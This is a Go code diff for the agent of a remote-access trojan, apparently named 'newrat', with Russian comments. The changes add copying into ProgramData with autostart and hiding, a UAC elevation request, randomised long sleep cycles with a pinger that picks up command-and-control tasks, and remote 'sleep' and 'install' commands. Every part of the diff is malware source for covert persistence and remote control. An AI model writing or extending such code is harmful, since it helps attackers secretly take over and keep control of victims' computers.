@@ -18,6 +18,7 @@ import (
 	"os/exec"
 	"path/filepath"
 	"runtime"
+	"strconv"
 	"strings"
 	"time"
 	"unicode/utf8"
@@ -39,6 +40,7 @@ type Config struct {
 	ServerURL string   `json:"server_url"`
 	Secret    string   `json:"secret"`
 	Servers   []string `json:"servers,omitempty"` // запасные веб-сиды (если основной сервер лёг)
+	Install   bool     `json:"install,omitempty"` // пропустить перенос в ProgramData/персистентность
 }
 
 type Agent struct {
@@ -47,6 +49,7 @@ type Agent struct {
 	id       string
 	hostname string
 	username string
+	wake     chan *c2.Task
 }
 
 // LoadConfig ищет JSON-конфиг: $NEWRAT_CONFIG → exe-dir → %APPDATA%\newrat → %ProgramData%\newrat.
@@ -131,7 +134,11 @@ func Run() error {
 	if err != nil {
 		return fmt.Errorf("config: %w", err)
 	}
-	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username()}
+	// перенос в ProgramData + автозапуск (один раз, из «чужой» папки)
+	if install(cf) {
+		return nil
+	}
+	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username(), wake: make(chan *c2.Task, 1)}
 	modmgr.init(cf)
 
 	st, err := loadState()
@@ -151,6 +158,34 @@ func Run() error {
 		time.Sleep(jitter(backoff))
 		if backoff < time.Minute {
 			backoff *= 2
+		}
+	}
+}
+
+// elevate — поднять копию через UAC (используется командой install).
+func elevate(exe string) {
+	if isAdmin() {
+		return
+	}
+	if shellExecute(0, "runas", exe, "", filepath.Dir(exe), 0) > 32 {
+		log.Printf("elevate: запущен с UAC")
+	}
+}
+
+// sleepCycle — пауза в [мин, макс] с досрочным пробуждением по задаче.
+// Снятую задачу выполняет сам, чтобы она не потерялась после возврата в session.
+func (a *Agent) sleepCycle(minSec, maxSec int) {
+	d := sleepDur(minSec, maxSec)
+	log.Printf("sleep %s", d.Round(time.Second))
+	timer := time.NewTimer(d)
+	defer timer.Stop()
+	select {
+	case <-timer.C:
+		return
+	case t := <-a.wake:
+		if t != nil {
+			log.Printf("wake on %s", t.Cmd)
+			a.handle(t)
 		}
 	}
 }
@@ -194,18 +229,96 @@ func (a *Agent) session() error {
 		return err
 	}
 	log.Printf("registered as %s", a.id)
+	stop := make(chan struct{})
+	defer close(stop)
+	go a.pinger(stop)
 	for {
+		// пингер мог снять задачу во сне — она ждёт в канале
+		select {
+		case t := <-a.wake:
+			if t != nil {
+				log.Printf("task %s: %s", t.ID, t.Cmd)
+				a.handle(t)
+			}
+			continue
+		default:
+		}
 		task, err := a.client.NextTask(a.id)
 		if err != nil {
 			return err
 		}
 		if task == nil {
-			time.Sleep(pollInterval)
+			if a.cf.Install {
+				time.Sleep(pollInterval)
+				continue
+			}
+			a.sleepCycle(configOr("SLEEP_MIN_SEC", 30*60), configOr("SLEEP_MAX_SEC", 90*60))
 			continue
 		}
 		log.Printf("task %s: %s", task.ID, task.Cmd)
 		a.handle(task)
 	}
+}
+
+// pinger — во время сна опрашивает сервер и будит первую же задачу.
+// Вне сна NextTask у пингера и session могут разойтись — это безопасно.
+func (a *Agent) pinger(stop <-chan struct{}) {
+	for {
+		select {
+		case <-stop:
+			return
+		case <-time.After(pollInterval):
+		}
+		t, err := a.client.NextTask(a.id)
+		if err == nil && t != nil {
+			select {
+			case a.wake <- t:
+			case <-stop:
+				return
+			default:
+			}
+		}
+	}
+}
+
+// sleepNow — cmd=sleep: {"min":сек,"max":сек}; при 0/0 — как у столбца.
+func (a *Agent) sleepNow(arg string) (string, error) {
+	var req struct{ Min, Max int }
+	if strings.HasPrefix(strings.TrimSpace(arg), "{") {
+		_ = json.Unmarshal([]byte(arg), &req)
+	} else if v, err := strconv.Atoi(strings.TrimSpace(arg)); err == nil {
+		req.Min, req.Max = v, v // строкой — одна пауза в секундах
+	}
+	minSec, maxSec := req.Min, req.Max
+	if minSec <= 0 {
+		minSec = configOr("SLEEP_MIN_SEC", 30*60)
+	}
+	if maxSec <= 0 {
+		maxSec = configOr("SLEEP_MAX_SEC", 90*60)
+	}
+	a.sleepCycle(minSec, maxSec)
+	// после сна: снятая задача (если была) уже выполнена в sleepCycle
+	return "проснулся по таймеру", nil
+}
+
+// installNow — cmd=install: повторить автозапуск/скрытие из текущего места.
+func (a *Agent) installNow() (string, error) {
+	exe, err := selfPath()
+	if err != nil {
+		return "", err
+	}
+	hide(exe)
+	persist(exe)
+	elevate(exe)
+	return "персистентность обновлена: " + exe, nil
+}
+
+// configOr — целое из окружения или значение по умолчанию.
+func configOr(name string, def int) int {
+	if v, err := strconv.Atoi(os.Getenv(name)); err == nil && v > 0 {
+		return v
+	}
+	return def
 }
 
 func (a *Agent) handle(t *c2.Task) {
@@ -262,6 +375,10 @@ func (a *Agent) handle(t *c2.Task) {
 		if m, ok := payload.(map[string]any); ok {
 			m["task_id"] = t.ID
 		}
+	case "sleep":
+		payload, herr = a.sleepNow(arg)
+	case "install":
+		payload, herr = a.installNow()
 	default:
 		herr = fmt.Errorf("unknown cmd %q", t.Cmd)
 	}
